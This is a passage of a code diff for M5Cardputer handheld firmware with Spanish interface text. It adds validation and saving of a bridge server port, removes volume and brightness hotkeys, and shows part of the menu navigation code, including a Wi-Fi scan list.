+                    setOut("[+] IP Bridge Guardada:\n" + serverIP + ":" + String(serverPort));
+                }
+                else if (inputActionType == 7) {
+                    val.trim();
+                    int p = val.toInt();
+                    if (p > 0 && p <= 65535) {
+                        serverPort = p;
+                        prefs.putInt("server_port", serverPort);
+                    }
+                    setOut("[+] Puerto Bridge Guardado:\n" + serverIP + ":" + String(serverPort));
                 }
             }
             return;
         }
         if (st != ST_INPUT) {
             for (auto c : status.word) {
-                if (c == '-' || c == '=') {
-                    speakerVolume = constrain(speakerVolume + (c == '=' ? 25 : -25), 0, 255);
-                    M5Cardputer.Speaker.setVolume(speakerVolume);
-                    prefs.putInt("vol", speakerVolume);
-                    M5Cardputer.Speaker.tone(c == '=' ? 1100 : 750, 45);
-                    M5Cardputer.Display.fillRect(0, 0, gW, 18, C_DARKBG);
-                    M5Cardputer.Display.setTextColor(C_ACCENT, C_DARKBG);
-                    M5Cardputer.Display.setCursor(4, 5);
-                    M5Cardputer.Display.print("VOLUMEN BOCINA: " + String((speakerVolume * 100) / 255) + "%");
-                    return;
-                }
-                if (c == '[' || c == ']') {
-                    screenBrightness = constrain(screenBrightness + (c == ']' ? 30 : -30), 20, 255);
-                    M5Cardputer.Display.setBrightness(screenBrightness);
-                    prefs.putInt("bright", screenBrightness);
-                    M5Cardputer.Display.fillRect(0, 0, gW, 18, C_DARKBG);
-                    M5Cardputer.Display.setTextColor(C_ACCENT, C_DARKBG);
-                    M5Cardputer.Display.setCursor(4, 5);
-                    M5Cardputer.Display.print("BRILLO LCD: " + String((screenBrightness * 100) / 255) + "%");
-                    return;
-                }
                 if (c == ';') {
                     if (st == ST_MAIN_MENU) mainIndex = (mainIndex - 1 + mainModes.size()) % mainModes.size();
                     else if (st == ST_WIFI_SCAN) wifiListIndex = (wifiListIndex - 1 + scannedWifiLabels.size()) % scannedWifiLabels.size();
